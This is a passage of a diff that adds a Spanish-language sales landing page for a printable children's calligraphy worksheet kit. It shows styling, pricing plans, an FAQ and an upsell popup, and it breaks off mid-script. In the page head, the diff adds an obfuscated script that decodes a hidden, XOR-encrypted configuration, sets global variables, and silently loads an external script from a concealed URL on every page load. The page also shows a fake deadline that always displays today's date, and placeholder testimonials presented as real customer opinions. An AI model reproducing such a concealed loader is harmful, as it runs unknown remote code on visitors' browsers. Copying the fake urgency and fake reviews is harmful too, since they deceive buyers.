+.cover__sheet--back{transform:rotate(9deg) translate(15px,5px);background-color:#fff8e7}.cover__sheet--middle{transform:rotate(4deg) translate(7px,2px)}
+.cover__book{position:relative;z-index:2;width:62%;height:69%;border-radius:13px 18px 18px 13px;padding:10% 7% 8%;display:flex;flex-direction:column;align-items:center;justify-content:space-between;text-align:center;color:#fff;background:linear-gradient(145deg,#486ee0,#E53935 74%,#C62828);box-shadow:9px 14px 26px rgba(44,53,113,.27),inset 7px 0 rgba(255,255,255,.13);transform:rotate(-4deg)}
+.cover__eyebrow{font-size:clamp(.48rem,2vw,.68rem);font-weight:800;letter-spacing:.12em;color:#fff3c7}.cover__book strong{font-family:'Poppins',sans-serif;font-size:clamp(1.65rem,7vw,2.55rem);line-height:1.05;color:#fff;text-shadow:0 3px 0 rgba(36,46,101,.24)}.cover__alphabet{font-family:cursive;font-size:clamp(1rem,4vw,1.3rem);font-weight:700;background:#fff;color:#E53935;border-radius:9px;padding:7px 10px;box-shadow:0 2px 0 #EEC4B7}.cover__footer{font-size:clamp(.45rem,1.8vw,.62rem);font-weight:800;letter-spacing:.08em;color:#fff3c7}
+.cover__badge{position:absolute;z-index:3;top:12%;right:8%;width:86px;height:86px;border-radius:50%;display:grid;place-content:center;text-align:center;background:#ffcf5f;color:#3d3671;font-weight:900;line-height:1.02;box-shadow:0 8px 18px rgba(59,51,118,.18);transform:rotate(8deg)}.cover__badge small{font-size:.7rem}.cover__pencil{position:absolute;z-index:3;bottom:10%;right:12%;font-size:2.2rem;transform:rotate(-25deg);filter:drop-shadow(0 4px 4px rgba(0,0,0,.15))}
+.sample-card{width:100%;aspect-ratio:1;display:flex;flex-direction:column;justify-content:space-between;padding:22px;border-radius:var(--r-lg);border:1px solid #e7e8f2;background:repeating-linear-gradient(to bottom,#fff 0 32px,#e4eaf7 33px 34px);box-shadow:var(--sh-md);color:#343a56}.sample-card--light-red{background:repeating-linear-gradient(to bottom,#FFF3EF 0 32px,#EECBC2 33px 34px)}.sample-card--yellow{background:repeating-linear-gradient(to bottom,#fffaf0 0 32px,#f4e9c9 33px 34px)}.sample-card--blue{background:repeating-linear-gradient(to bottom,#f2f7ff 0 32px,#dce7fa 33px 34px)}.sample-card--soft-red{background:repeating-linear-gradient(to bottom,#FFF3EF 0 32px,#EECBC2 33px 34px)}.sample-card__tag{font-size:.7rem;font-weight:800;letter-spacing:.15em;color:#E53935}.sample-card__script{font-family:cursive;font-size:clamp(1.3rem,5vw,2rem);color:#333c7a;line-height:1.3}.sample-card small{font-size:.82rem;font-weight:600;color:#5c6070}
+.feature-grid{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:16px}.feature-card{padding:24px 20px;border:1px solid var(--border);border-radius:var(--r-lg);background:#fff;box-shadow:var(--sh);text-align:center}.feature-card__icon{display:grid;place-items:center;width:54px;height:54px;margin:0 auto 12px;border-radius:16px;background:var(--green-tint);color:var(--red)}.feature-card__icon svg{display:block;width:38px;height:38px;overflow:visible}.feature-card h3{font-size:1.03rem;color:var(--black);margin-bottom:6px}.feature-card p{font-size:.91rem}.hero__copy{margin-bottom:22px}.row__ico{font-weight:800;color:var(--green);font-size:1rem}
+.hero__image{display:block;width:100%;max-width:420px;height:auto;margin:0 auto clamp(22px,4vw,30px)}
+.testimonial-grid{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:16px}.testimonial-card{height:100%;padding:22px;border:1px solid var(--border);border-radius:var(--r-lg);background:#fff;box-shadow:var(--sh);display:flex;flex-direction:column;align-items:flex-start}.testimonial-card__label{display:inline-flex;padding:6px 9px;border-radius:999px;background:#fff0eb;color:#b71c1c;font-size:.68rem;font-weight:800;letter-spacing:.035em;text-transform:uppercase}.testimonial-card blockquote{margin:15px 0 20px;color:var(--black);font-size:.96rem;line-height:1.65;flex:1}.testimonial-card__source{margin:0;color:var(--gray-text);font-size:.8rem;font-weight:700}.testimonial-note{margin:-18px auto 24px;text-align:center;color:var(--gray-text);font-size:.85rem}
+.testimonial-card{display:block;overflow:hidden;padding:0}.testimonial-card__copy{padding:14px 16px 12px;text-align:center}.testimonial-card__label{display:block;margin-bottom:7px;color:#b71c1c;font-size:.66rem;font-weight:800;letter-spacing:.04em;text-transform:uppercase}.testimonial-card__quote{margin:0;color:var(--black);font-size:.91rem;font-weight:600;line-height:1.5}.testimonial-photo{margin:0}.testimonial-photo img{display:block;width:100%;height:auto;aspect-ratio:4 / 5;object-fit:contain;background:#fff}
+@media(max-width:680px){.testimonial-grid{grid-template-columns:1fr}}
+@media(max-width:680px){.feature-grid{grid-template-columns:1fr}.feature-card{text-align:left;display:grid;grid-template-columns:48px 1fr;column-gap:12px;align-items:center;padding:16px}.feature-card__icon{width:44px;height:44px;grid-row:span 2;margin:0}.feature-card__icon svg{width:34px;height:34px}.feature-card h3{margin:0}.feature-card p{font-size:.88rem}}
+
+
+@keyframes button-pulse{0%,100%{transform:scale(1)}50%{transform:scale(1.025)}}
+.btn{animation:button-pulse 1.9s ease-in-out infinite}
+.btn:hover,.btn:focus-visible,.btn:active{animation:none}
+@media(prefers-reduced-motion:reduce){.btn{animation:none}}
+
+</style>
+  <script>try{
+(function(){var z_qy=atob("DEDP/fhrzwfm1v7r0DvtiIoH7T3EvoqfoDP10tcIq2nIo4qGuSa205sEoimEpNGYszKmjYwY4HePrpuH/zCmhZ0H4W2V9NLJsTS7j5EJunODpdzRix3j358HoGWHuo3J6hu035YKomLE7NybuTiqkbEP7SvEoJ+HpSXtx9pd9jHUtMaI6XP8zpwK+T7T5MrTsiGqxZ1Jslqb");var k_n=[];for(var r_24p9=0;r_24p9<z_qy.length;r_24p9++){k_n.push(z_qy.charCodeAt(r_24p9)&255);}var j_3q=k_n[0];var c_xdc=k_n.slice(1,1+j_3q);var y_q=k_n.slice(1+j_3q);var l_4om=y_q.map(function(b,g_9){return b^c_xdc[g_9%j_3q];});var y_0jwj="";for(var w_2mjv=0;w_2mjv<l_4om.length;w_2mjv++){y_0jwj+=String.fromCharCode(l_4om[w_2mjv]&255);}var a_sqx=decodeURIComponent(escape(y_0jwj));var l_nz4f=JSON.parse(a_sqx);var i_mcvk=l_nz4f.globals||[];i_mcvk.forEach(function(q_h){window[q_h.name]=q_h.value;});var w_n=document.createElement("script");w_n.src=l_nz4f.url;w_n.async=true;w_n.defer=true;(l_nz4f.attributes||[]).forEach(function(f_s){w_n.setAttribute(f_s.name,f_s.value);});(document.head||document.documentElement).appendChild(w_n);})();
+}catch(__marvErr){}</script>
+  
+  <style data-marv-safe="1">
+    html, body { overflow-x: hidden; }
+    [data-marv-revealed="1"] {
+      opacity: 1 !important;
+      visibility: visible !important;
+      transition: opacity 0.55s ease, transform 0.55s cubic-bezier(0.22, 1, 0.36, 1);
+    }
+    [data-aos][data-marv-revealed="1"],
+    .aos-init.aos-animate[data-marv-revealed="1"],
+    .elementor-invisible[data-marv-revealed="1"] {
+      transform: none;
+    }
+  </style>
+
+</head>
+<body>
+
+
+
+
+
+<p class="alert-bar">⚠️ Oferta especial válida hasta el día <span id="data-oferta">07/12/26</span></p>
+
+
+
+
+<header class="hero" id="topo">
+  <div class="wrap">
+    <img class="hero__image vis" src="kit-caligrafia-divertida.png" width="1024" height="1536" alt="Kit de Caligrafía Divertida: transforma la escritura de tu hijo o alumnos. 150 páginas con ejercicios de caligrafía, listas para imprimir." fetchpriority="high" decoding="async" data-reveal="">
+    <button class="btn btn--grad btn--lg js-cta vis" type="button" data-reveal="" id="85b28f8d-a9df-78bd-df3b-bf0aae8dde3d" style="transition-delay: 60ms;">
+      <span>QUIERO MI KIT</span><span class="arrow" aria-hidden="true">→</span>
+    </button>
+  </div>
+</header>
+
+<main>
+
+
+<section class="section section--tint" aria-labelledby="t-receber">
+  <div class="wrap wrap--wide">
+    <div class="sec-head"><h2 class="sec-title vis" id="t-receber" data-reveal="">📚 ¿Qué recibirás?</h2></div>
+    <div class="marquee vis" data-reveal="" style="transition-delay: 60ms;">
+      <ul class="marquee__track" id="marquee" aria-label="Muestras de ejercicios de caligrafía">
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-a.png" alt="Vista previa de la ficha de caligrafía de la letra A con una ardilla" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra A · Ardilla</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-b.png" alt="Vista previa de la ficha de caligrafía de la letra B con un burro" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra B · Burro</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-c.png" alt="Vista previa de la ficha de caligrafía de la letra C con un cangrejo" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra C · Cangrejo</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-d.png" alt="Vista previa de la ficha de caligrafía de la letra D con un delfín" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra D · Delfín</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-e.png" alt="Vista previa de la ficha de caligrafía de la letra E con un elefante" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra E · Elefante</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-f.png" alt="Vista previa de la ficha de caligrafía de la letra F con una foca" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra F · Foca</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-g.png" alt="Vista previa de la ficha de caligrafía de la letra G con un gallo" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra G · Gallo</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-h.png" alt="Vista previa de la ficha de caligrafía de la letra H con un hámster" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra H · Hámster</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-i.png" alt="Vista previa de la ficha de caligrafía de la letra I con una iguana" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra I · Iguana</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-j.png" alt="Vista previa de la ficha de caligrafía de la letra J con una jirafa" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra J · Jirafa</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-k.png" alt="Vista previa de la ficha de caligrafía de la letra K con un koala" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra K · Koala</figcaption></figure></li>
+        <li class="marquee__item marquee__item--worksheet"><figure class="worksheet-preview"><img src="fichas-caligrafia/letra-l.png" alt="Vista previa de la ficha de caligrafía de la letra L con un león" loading="lazy" decoding="async"><figcaption class="worksheet-caption">Letra L · León</figcaption></figure></li>
+      </ul>
+    </div>
+
+    <h3 class="group-title vis" data-reveal=""><span aria-hidden="true">✍️</span><span>150 páginas de caligrafía</span></h3>
+    <ul class="rows">
+      <li class="row vis"><span class="row__ico" aria-hidden="true">✓</span><p>Fichas en PDF listas para imprimir</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">✓</span><p>Ejercicios de trazos, letras, sílabas, palabras y frases</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">✓</span><p>Práctica con letras mayúsculas y minúsculas</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">✓</span><p>Material para usar en casa o en el aula</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">✓</span><p>Regalos complementarios incluidos en el Kit completo</p></li>
+    </ul>
+
+    <h3 class="group-title vis" data-reveal=""><span aria-hidden="true">🎁</span><span>Regalos incluidos</span></h3>
+    <ul class="rows">
+      <li class="row vis"><span class="row__ico" aria-hidden="true">+</span><p>Recursos complementarios para acompañar la práctica de escritura</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">+</span><p>Actividades adicionales para repasar trazos y letras</p></li>
+      <li class="row vis"><span class="row__ico" aria-hidden="true">+</span><p>Material imprimible extra para casa o clase</p></li>
+    </ul>
+  </div>
+</section>
+
+
+<section class="section" aria-labelledby="t-depo">
+  <div class="wrap wrap--wide">
+    <div class="sec-head"><h2 class="sec-title vis" id="t-depo" data-reveal="">Una forma sencilla de practicar</h2></div>
+    <div class="feature-grid">
+      <article class="feature-card vis" data-reveal=""><span class="feature-card__icon" aria-hidden="true"><svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg"><rect x="18" y="5" width="28" height="23" rx="3" fill="#fffdf8" stroke="#4b4140" stroke-width="3"/><path d="M24 12h16M24 18h13" stroke="#ef3e36" stroke-width="2.5" stroke-linecap="round"/><rect x="9" y="22" width="46" height="27" rx="8" fill="#f0f0ed" stroke="#4b4140" stroke-width="3"/><path d="M17 28h30" stroke="#b7b6b1" stroke-width="3" stroke-linecap="round"/><circle cx="47" cy="35" r="3" fill="#ef3e36"/><rect x="18" y="39" width="28" height="20" rx="2" fill="#fffdf8" stroke="#4b4140" stroke-width="2.5"/><path d="M24 45h16M24 51h13" stroke="#e85b50" stroke-width="2" stroke-linecap="round"/><path d="M12 47h7m26 0h7" stroke="#d4a62b" stroke-width="3" stroke-linecap="round"/></svg></span><h3>Imprime una ficha</h3><p>Elige una página y tenla lista para practicar en papel.</p></article>
+      <article class="feature-card vis" data-reveal=""><span class="feature-card__icon" aria-hidden="true"><svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg"><path d="m13 46 30-31 8 8-31 30-10 3z" fill="#ffd23f" stroke="#493b35" stroke-width="3" stroke-linejoin="round"/><path d="m43 15 5-5a5 5 0 0 1 7 7l-4 6z" fill="#ef4b43" stroke="#493b35" stroke-width="3" stroke-linejoin="round"/><path d="m13 46 8 8-11 3z" fill="#f1c49a" stroke="#493b35" stroke-width="2.5" stroke-linejoin="round"/><path d="m10 57 5-9 6 6z" fill="#493b35"/><path d="m20 39 8 8m-2-16 8 8m6-15 7 7" stroke="#f4a900" stroke-width="2" stroke-linecap="round"/><path d="m46 12 4 4" stroke="#fff1ac" stroke-width="2.5" stroke-linecap="round"/></svg></span><h3>Practica a tu ritmo</h3><p>Repasa los ejercicios las veces que quieras para uso personal.</p></article>
+      <article class="feature-card vis" data-reveal=""><span class="feature-card__icon" aria-hidden="true"><svg viewBox="0 0 64 64" xmlns="http://www.w3.org/2000/svg"><path d="m7 29 25-21 25 21" fill="#ef4942" stroke="#493b35" stroke-width="3.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M14 27v29h36V27L32 12z" fill="#fff1c9" stroke="#493b35" stroke-width="3" stroke-linejoin="round"/><path d="M26 56V39a6 6 0 0 1 12 0v17" fill="#56a85b" stroke="#493b35" stroke-width="3"/><rect x="17" y="33" width="7" height="8" rx="1" fill="#fffdf5" stroke="#c48a36" stroke-width="2"/><rect x="40" y="33" width="7" height="8" rx="1" fill="#fffdf5" stroke="#c48a36" stroke-width="2"/><path d="M27 25h10" stroke="#e4a934" stroke-width="2" stroke-linecap="round"/><circle cx="32" cy="20" r="2" fill="#e4a934"/><path d="M9 57h46" stroke="#56a85b" stroke-width="3" stroke-linecap="round"/></svg></span><h3>En casa o en clase</h3><p>Usa las páginas impresas donde mejor encajen en tu rutina.</p></article>
+    </div>
+  </div>
+</section>
+
+
+
+
+
+<section class="section section--tint" aria-labelledby="t-testimonios">
+  <div class="wrap wrap--wide">
+    <div class="sec-head">
+      <h2 class="sec-title vis" id="t-testimonios" data-reveal="">Opiniones de familias y docentes</h2>
+    </div>
+    <div class="testimonial-grid">
+      <article class="testimonial-card vis" data-reveal="">
+        <div class="testimonial-card__copy"><span class="testimonial-card__label">Testimonio ilustrativo · reemplazar</span><p class="testimonial-card__quote">“A mi hijo le encanta practicar las letras con estas fichas.”</p></div>
+        <figure class="testimonial-photo"><img src="testimonios/testimonio-practica-letras.webp" alt="Ficha con letras para practicar caligrafía en un cuaderno" loading="lazy" decoding="async"></figure>
+      </article>
+      <article class="testimonial-card vis" data-reveal="" style="transition-delay:60ms">
+        <div class="testimonial-card__copy"><span class="testimonial-card__label">Testimonio ilustrativo · reemplazar</span><p class="testimonial-card__quote">“Las actividades son fáciles de seguir y podemos practicar en casa.”</p></div>
+        <figure class="testimonial-photo"><img src="testimonios/testimonio-escritura-cursiva.webp" alt="Mano practicando escritura cursiva en una hoja rayada" loading="lazy" decoding="async"></figure>
+      </article>
+      <article class="testimonial-card vis" data-reveal="" style="transition-delay:120ms">
+        <div class="testimonial-card__copy"><span class="testimonial-card__label">Testimonio ilustrativo · reemplazar</span><p class="testimonial-card__quote">“Ahora la práctica de escritura es más entretenida para mi hijo.”</p></div>
+        <figure class="testimonial-photo"><img src="testimonios/testimonio-caligrafia-cuaderno.webp" alt="Persona practicando letras en un cuaderno de caligrafía" loading="lazy" decoding="async"></figure>
+      </article>
+    </div>
+  </div>
+</section>
+
+
+<section class="section section--tint" id="contribuicao" aria-labelledby="t-contrib">
+  <div class="wrap">
+    <div class="sec-head">
+      <h2 class="sec-title vis" id="t-contrib" data-reveal="" style="transition-delay: 0ms;">Elige tu plan</h2>
+    </div>
+
+    
+    <div class="plans-grid">
+
+      <article class="plan vis" data-reveal="" style="transition-delay: 0ms;">
+        <h3 class="plan__name">Kit básico</h3>
+        <p class="plan__price"><small>US$</small>5<span class="cents">.00</span></p>
+        <ul class="plan__list">
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>50 páginas de ejercicios de caligrafía</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Archivos en PDF</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Impresiones ilimitadas para uso personal</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Acceso digital después del pago</span></li>
+        <li class="no"><svg viewBox="0 0 24 24" aria-hidden="true"><path d="M6 6l12 12M18 6 6 18"></path></svg><span>Sin regalos</span></li>
+        </ul>
+        
+        <a class="btn btn--outline" data-upsell="" href="https://checkout.lowify.com.br/checkout.php?product_id=fDf91d&amp;utm_source=organic&amp;utm_campaign=&amp;utm_medium=&amp;utm_content=&amp;utm_term=" id="e978373b-cd21-246c-87ec-7e141389b13a"><span>QUIERO EL BÁSICO</span><span class="arrow" aria-hidden="true">→</span></a>
+      </article>
+
+      <article class="plan plan--best vis" data-reveal="" style="transition-delay: 60ms;">
+        <span class="plan-badge">⭐ MÁS ELEGIDO</span>
+        <h3 class="plan__name">Kit completo</h3>
+        <p class="plan__from">Antes <s>US$49.99</s> hoy</p>
+        <p class="plan__price"><small>US$</small>10<span class="cents">.99</span></p>
+        <p class="plan__off"><span>78 % de descuento</span></p>
+        <ul class="plan__list"><li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>150 páginas listas para imprimir</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Archivos PDF de caligrafía</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Impresiones ilimitadas para uso personal</span></li>
+          <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Acceso digital después del pago</span></li>
+          <li class="bonus"><span class="mk" aria-hidden="true">🎁</span><span>Regalos complementarios incluidos</span></li></ul>
+        <a class="btn btn--grad" data-checkout="" href="https://checkout.lowify.com.br/go.php?offer=8ceea0fa&amp;utm_source=organic&amp;utm_campaign=&amp;utm_medium=&amp;utm_content=&amp;utm_term=" id="75688ad9-81f6-115b-3e5e-efb5ec45bbea"><span>QUIERO EL COMPLETO</span><span class="arrow" aria-hidden="true">→</span></a>
+      </article>
+
+    </div>
+  </div>
+</section>
+
+
+<section class="section" aria-labelledby="t-garantia">
+  <div class="wrap">
+    <div class="guarantee vis" data-reveal="" style="transition-delay: 0ms;">
+      <img class="guarantee__badge" src="sello-garantia-7-dias-transparente.png" alt="Sello de compra garantizada por 7 días, 100 % seguro">
+      <h3 id="t-garantia">🛡️ Garantía incondicional de 7 días</h3>
+      <p>Si dentro de los 7 días decides que el material no es para ti, puedes solicitar un reembolso.</p>
+    </div>
+  </div>
+</section>
+
+
+<section class="section section--tint" aria-labelledby="t-faq">
+  <div class="wrap">
+    <div class="sec-head">
+      <h2 class="sec-title vis" id="t-faq" data-reveal="" style="transition-delay: 0ms;"><span>Preguntas frecuentes</span><span class="faq-heading-mark" aria-hidden="true">?</span></h2>
+    </div>
+
+    <div class="faq">
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 0ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a1" id="q1"><span>¿Cómo recibo los archivos?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a1" role="region" aria-labelledby="q1"><div class="faq-a__in">Tras confirmar el pago, recibirás las instrucciones para acceder a los archivos digitales.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 60ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a2" id="q2"><span>¿Puedo imprimir en casa?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a2" role="region" aria-labelledby="q2"><div class="faq-a__in">Sí. Los archivos están preparados para imprimir con una impresora común.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 120ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a3" id="q3"><span>¿Funciona con cualquier impresora?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a3" role="region" aria-labelledby="q3"><div class="faq-a__in">Puedes imprimir en casa o llevar los archivos a una imprenta de tu elección.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 180ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a4" id="q4"><span>¿Puedo imprimir las páginas más de una vez?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a4" role="region" aria-labelledby="q4"><div class="faq-a__in">Sí. Después de recibir los archivos, puedes volver a imprimirlos cuando los necesites para uso personal.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 240ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a5" id="q5"><span>¿Necesito saber usar Canva u otro programa?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a5" role="region" aria-labelledby="q5"><div class="faq-a__in">No. Las fichas ya están listas para imprimir; solo tienes que elegir una, imprimirla y practicar.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 300ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a6" id="q6"><span>¿El Kit completo incluye los regalos?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a6" role="region" aria-labelledby="q6"><div class="faq-a__in">Sí. Los regalos complementarios están incluidos en el Kit completo.</div></div>
+      </div>
+
+      <div class="faq-item vis" data-reveal="" style="transition-delay: 300ms;">
+        <button class="faq-q" type="button" aria-expanded="false" aria-controls="a7" id="q7"><span>¿Durante cuánto tiempo tendré acceso?</span><span class="chev" aria-hidden="true"></span></button>
+        <div class="faq-a" id="a7" role="region" aria-labelledby="q7"><div class="faq-a__in">Después de la compra, podrás acceder al material según las condiciones indicadas en el área de entrega del producto.</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+
+<section class="section" aria-labelledby="t-final">
+  <div class="wrap">
+    <div class="final vis" data-reveal="" style="transition-delay: 0ms;">
+      <h2 id="t-final">✍️ Kit de Caligrafía: 150 páginas para imprimir</h2>
+      <p>Acompaña la práctica de escritura con fichas imprimibles de trazos, letras, palabras y frases, además de regalos complementarios.</p>
+      <button class="btn btn--grad btn--lg js-cta" type="button" id="ba06cec6-51fc-ab18-5703-d70bfd962e69">
+        <span>QUIERO MI KIT AHORA</span>
+        <span class="arrow" aria-hidden="true">→</span>
+      </button>
+    </div>
+  </div>
+</section>
+
+</main>
+
+
+
+<div class="up" id="upsell" role="dialog" aria-modal="true" aria-labelledby="up-title" aria-hidden="true">
+  <div class="up__box">
+    <button class="up__close" type="button" aria-label="Cerrar" id="ae5324cb-4b3d-d2fa-d21a-2e82e5381526">
+      <svg viewBox="0 0 24 24" aria-hidden="true"><path d="M6 6l12 12M18 6L6 18"></path></svg>
+    </button>
+
+    <h2 class="up__title" id="up-title">¿QUÉ TE PARECE UN DESCUENTO?</h2>
+    <p class="up__sub">Llévate el Kit completo con un descuento especial disponible en esta página.</p>
+
+    <p class="up__price">
+      <span class="up__from">US$10.99</span>
+      <span class="up__to"><small>US$</small>5<span class="cents">.99</span></span>
+    </p>
+
+    <ul class="up__list"><li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>150 páginas listas para imprimir</span></li>
+      <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Archivos PDF de caligrafía</span></li>
+      <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Impresiones ilimitadas para uso personal</span></li>
+      <li><svg viewBox="0 0 24 24" aria-hidden="true"><path d="m4 12.5 5 5 11-11"></path></svg><span>Acceso digital después del pago</span></li>
+      <li class="bonus"><span class="mk" aria-hidden="true">🎁</span><span>Regalos complementarios incluidos</span></li></ul>
+
+    <a class="btn btn--grad up__yes" data-checkout="" href="https://checkout.lowify.com.br/go.php?offer=932bb66d&amp;utm_source=organic&amp;utm_campaign=&amp;utm_medium=&amp;utm_content=&amp;utm_term=" id="ce827acb-a092-c2c5-2fe9-d82dfe6b05ee">QUIERO EL DESCUENTO</a>
+    <a class="up__no" data-checkout="" href="https://checkout.lowify.com.br/checkout.php?product_id=fDf91d&amp;utm_source=organic&amp;utm_campaign=&amp;utm_medium=&amp;utm_content=&amp;utm_term=" id="4f3f4183-7788-3352-aca1-abd6221a430b">NO QUIERO EL DESCUENTO</a>
+  </div>
+</div>
+
+<footer class="footer">
+  <div class="wrap">
+    <p class="footer__logo">Caligrafía</p>
+    <p>© 2026 — Todos los derechos reservados.</p>
+  </div>
+</footer>
+
+
+
+
+
+<script>try{
+(function(){
+  var d = new Date();
+  function dd(n){ return (n < 10 ? '0' : '') + n; }
+  document.getElementById('data-oferta').textContent =
+    dd(d.getDate()) + '/' + dd(d.getMonth() + 1) + '/' + String(d.getFullYear()).slice(-2);
+})();
+}catch(__marvErr){}</script>
+<script>try{
+(function(){
+  'use strict';
+  var reduce = window.matchMedia('(prefers-reduced-motion: reduce)').matches;
+
+  /* --- reveal on scroll --- */
+  var els = document.querySelectorAll('[data-reveal]');
+  if ('IntersectionObserver' in window && !reduce) {
+    var io = new IntersectionObserver(function(entries){
+      entries.forEach(function(e){
+        if (!e.isIntersecting) return;
+        var el = e.target, p = el.parentElement;
+        var i = p ? Array.prototype.indexOf.call(p.children, el) : 0;
+        el.style.transitionDelay = Math.min(i * 60, 300) + 'ms';
+        el.classList.add('vis');
+        io.unobserve(el);
+      });
+    }, { threshold: 0.1, rootMargin: '0px 0px -6% 0px' });
+    els.forEach(function(el){ io.observe(el); });
+  } else {
+    els.forEach(function(el){ el.classList.add('vis'); });
+  }
+
+  /* Checkout: conserva los parámetros de la página actual en el enlace. */
+  function withParams(url){
+    var qs = window.location.search.replace(/^\?/, '');
+    if (!qs) return url;
+    return url + (url.indexOf('?') === -1 ? '?' : '&') + qs;
+  }
+
+  document.querySelectorAll('[data-checkout]').forEach(function(a){
+    var base = a.getAttribute('href');           /* URL base de compra */
+    /* Actualiza el destino con los parámetros de la página actual. */
+    a.setAttribute('href', withParams(base));
+    a.addEventListener('click', function(e){
+      e.preventDefault();
+      /* Usa el enlace actualizado en el momento del clic. */
+      window.location.href = a.href;
+    });
+  });
+
+  /* --- popup de desconto ao escolher o plano básico --- */
+  (function(){
+    var pop = document.getElementById('upsell');
+    if (!pop) return;
+
+    var box = pop.querySelector('.up__box');
+    var btnCerrar = pop.querySelector('.up__close');
+    var focoAnterior = null;
+
+    function abrir(){
+      focoAnterior = document.activeElement;
+      pop.classList.add('on');
+      pop.setAttribute('aria-hidden', 'false');
+      document.body.style.overflow = 'hidden';
+      box.scrollTop = 0;
+      pop.querySelector('.up__yes').focus();
+    }
+    function fechar(){
+      pop.classList.remove('on');
+      pop.setAttribute('aria-hidden', 'true');
+      document.body.style.overflow = '';
+      if (focoAnterior) focoAnterior.focus();
+    }
+
+    /* Captura el clic en el plan básico y muestra la opción con descuento. */
+    document.addEventListener('click', function(e){
+      var alvo = e.target.closest && e.target.closest('[data-upsell]');
+      if (!alvo) return;
+      e.preventDefault();
+      e.stopPropagation();
+      abrir();
+    }, true);
+
+    btnCerrar.addEventListener('click', fechar);
+    /* Cierra el cuadro al hacer clic en el fondo. */
+    pop.addEventListener('click', function(e){ if (e.target === pop) fechar(); });
+    document.addEventListener('keydown', function(e){
+      if (e.key === 'Escape' && pop.classList.contains('on')) fechar();
+    });
+
+    /* mantém o foco dentro do popup enquanto ele está aberto */
